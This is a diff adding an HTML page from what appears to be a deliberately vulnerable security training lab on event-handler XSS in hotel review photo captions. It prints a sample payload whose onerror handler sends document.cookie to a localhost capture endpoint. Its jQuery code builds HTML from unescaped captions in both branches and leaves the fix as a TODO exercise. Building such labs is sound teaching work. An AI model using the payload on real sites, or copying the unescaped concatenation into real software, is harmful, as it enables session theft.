@@ -1,0 +1,59 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Photo Captions &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>Hotel photo captions</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <h3>Attack #7 &mdash; Event-Handler XSS</h3>
+      <p class="muted">
+        Each review's "photo caption" is rendered next to a deliberately broken image
+        (<code>src="broken.jpg"</code>), as HTML built with string concatenation.
+        No <code>&lt;script&gt;</code> tag is needed -- an <code>onerror=</code> handler
+        fires the moment the broken image fails to load.
+      </p>
+      <p class="muted">
+        Try leaving a review (React app) with photo caption:
+        <code>"&gt;&lt;img src=x onerror="fetch('http://localhost:4000/capture?attack=event_handler_xss&cookie='+document.cookie)"&gt;</code>
+      </p>
+    </div>
+    <div id="captions"></div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    var hotelId = new URLSearchParams(window.location.search).get('hotelId') || '1';
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">event_handler_xss: ' + (isVulnerable('event_handler_xss') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $.getJSON(API_BASE + '/api/hotels/' + hotelId + '/reviews', function (reviews) {
+        var vulnerable = isVulnerable('event_handler_xss');
+        var html = '';
+        $.each(reviews, function (_, review) {
+          if (!review.photoCaption) return;
+          if (vulnerable) {
+            // VULNERABLE: caption text is spliced directly into an attribute-less
+            // position right after a deliberately-broken <img>, so any markup in
+            // it -- including an onerror= handler -- becomes live HTML.
+            html += '<div class="box"><img src="broken.jpg" width="40" height="40">' + review.photoCaption + '</div>';
+          } else {
+            // TODO(you): fix for Event-Handler XSS (#7). Escape photoCaption
+            // (encode <, >, ", ', &) before building this HTML string, or build
+            // the DOM node with .text() instead of raw HTML concatenation.
+            html += '<div class="box"><img src="broken.jpg" width="40" height="40">' + review.photoCaption + '</div>';
+          }
+        });
+        $('#captions').html(html || '<p class="muted">No photo captions yet for this hotel.</p>');
+      });
+    });
+  </script>
+</body>
+</html>
